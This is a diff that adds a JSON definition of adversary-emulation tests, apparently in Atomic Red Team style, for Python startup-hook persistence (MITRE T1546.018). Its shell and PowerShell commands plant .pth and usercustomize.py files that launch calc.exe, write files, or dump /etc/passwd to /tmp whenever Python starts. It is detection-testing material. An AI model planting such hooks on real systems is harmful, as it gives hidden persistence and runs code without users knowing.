@@ -1,0 +1,37 @@
+{
+  "ID": "T1546.018",
+  "Title": "Event Triggered Execution: Python Startup Hooks",
+  "Description": "This technique covers establishing persistence by abusing Python's automatic startup hook mechanisms (such as .pth files in site-packages and usercustomize.py) so that arbitrary code executes whenever Python is invoked on the system.",
+  "atomic_tests": [
+    {
+      "title": "Python Startup Hook - atomic_hook.pth (Windows)",
+      "auto_generated_guid": "57289962-21dc-4501-b756-80cd30608d9f",
+      "description": "Creates a Python virtual environment and drops a malicious atomic_hook.pth file into its site-packages directory to spawn calc.exe whenever Python starts.",
+      "command": "$TempDir = Join-Path $env:TEMP \"atomic_pth_win\"\nNew-Item -ItemType Directory -Path $TempDir -Force\n& \"#{python_exe}\" -m venv \"$TempDir\\env\"\n$SitePackages = & \"$TempDir\\env\\Scripts\\python.exe\" -c \"import site; print(site.getsitepackages()[1])\"\n\"import os, subprocess; os.environ.get('CALC_SPAWNED') or (os.environ.update({'CALC_SPAWNED':'1'}) or subprocess.Popen(['calc.exe']))\" | Out-File -Encoding ASCII \"$SitePackages\\atomic_hook.pth\"\nGet-ChildItem -Path \"$SitePackages\" | Where-Object { $_.Name -like \"*.pth\" }\n& \"$TempDir\\env\\Scripts\\python.exe\" -c \"print('Triggering Hook via atomic_hook...')\"\n"
+    },
+    {
+      "title": "Python Startup Hook - usercustomize.py (Windows)",
+      "auto_generated_guid": "05cc7a2c-ce32-46f2-a358-f27f76718c39",
+      "description": "Writes a malicious usercustomize.py to the user site-packages directory to launch calc.exe whenever Python starts for that user.",
+      "command": "$UserDir = & \"#{python_exe}\" -c \"import site; print(site.getusersitepackages())\"\nif (!(Test-Path $UserDir)) { New-Item -ItemType Directory -Path $UserDir -Force }\n\"import os; os.system('calc.exe')\" | Out-File -FilePath \"$UserDir\\usercustomize.py\" -Encoding ASCII\nGet-ChildItem -Path \"$UserDir\"\n& \"#{python_exe}\" -c \"print('Triggering Hook via usercustomize...')\"\n"
+    },
+    {
+      "title": "Python Startup Hook - atomic_hook.pth (Linux)",
+      "auto_generated_guid": "a58c066d-f2f0-42a2-ab70-30af73f89e66",
+      "description": "Creates a Python virtual environment on Linux and writes a malicious atomic_hook.pth file into its site-packages directory that dumps /etc/passwd to a temp file when Python starts.",
+      "command": "TEMPDIR=\"/tmp/atomic_sitecust_posix\"\nmkdir -p \"$TEMPDIR\"\n\"#{python_exe}\" -m venv \"$TEMPDIR/env\"\nSITE_PACKAGES=$(\"$TEMPDIR/env/bin/#{python_exe}\" -c \"import site; print(site.getsitepackages()[0])\")\necho \"import os; os.system('cat /etc/passwd 1> /tmp/atomic_hook_poc.txt')\" > \"$SITE_PACKAGES/atomic_hook.pth\"\nls -la \"$SITE_PACKAGES/atomic_hook.pth\"\n\"$TEMPDIR/env/bin/python\" -c \"print('Triggering Hook via atomic_hook...')\"\nif [ -f /tmp/atomic_hook_poc.txt ]; then echo \"[+] Success: atomic_hook_poc.txt created under /tmp \\n\" $(ls -la /tmp/ | grep -w atomic_hook_poc.txt); else echo \"Failed: /tmp/atomic_hook_poc.txt not found\"; fi\n"
+    },
+    {
+      "title": "Python Startup Hook - atomic_hook.pth (macOS)",
+      "auto_generated_guid": "28ca4f81-fa96-47ff-8555-dde98017e89b",
+      "description": "Creates a Python virtual environment on macOS and writes a malicious atomic_hook.pth file that launches a specified application when Python starts.",
+      "command": "PYTHON_EXE=$(command -v #{python_exe} || command -v python)\nTEMPDIR=$(mktemp -d /tmp/atomic_python_hook_XX)\necho \"$TEMPDIR\" > /tmp/atomic_python_hook_path.txt\n$PYTHON_EXE -m venv \"$TEMPDIR/env\"\nSITE_PACKAGES=$(\"$TEMPDIR/env/bin/#{python_exe}\" -c \"import site; print(site.getsitepackages()[0])\")\necho \"import subprocess; subprocess.Popen(['open', '-a', '#{exe_name}'])\" > \"$SITE_PACKAGES/atomic_hook.pth\"\n\"$TEMPDIR/env/bin/python\" -c \"print('Triggering Hook via atomic_hook...')\"\n"
+    },
+    {
+      "title": "Python Startup Hook - usercustomize.py (Linux / MacOS)",
+      "auto_generated_guid": "6e78084a-a433-4702-a838-cc7b765d87e8",
+      "description": "Writes a malicious usercustomize.py to the user site-packages directory on Linux/macOS that runs a command and writes proof of execution to /tmp/poc.txt.",
+      "command": "PYTHON_EXE=$(command -v #{python_exe} || command -v python)\nUSER_PACKAGES=$($PYTHON_EXE -c \"import site; print(site.getusersitepackages())\")\nmkdir -p \"$USER_PACKAGES\"\necho \"import os; os.system('date > /tmp/poc.txt')\" > \"$USER_PACKAGES/usercustomize.py\"\nif [ -f \"$USER_PACKAGES/usercustomize.py\" ]; then echo \"Success: usercustomize.py created under $USER_PACKAGES\\n\" $(ls -la \"$USER_PACKAGES\" | grep usercustomize*); else echo \"Failed: usercustomize.py not found under $USER_PACKAGES\"; fi\n$PYTHON_EXE -c \"print('Triggering Hook via usercustomize.py...')\"\nif [ -f /tmp/poc.txt ]; then echo \"Success: poc.txt created under /tmp\\n\" $(ls -la /tmp/ | grep -w poc.txt); else echo \"Failed: /tmp/poc.txt not found\"; fi\n"
+    }
+  ]
+}
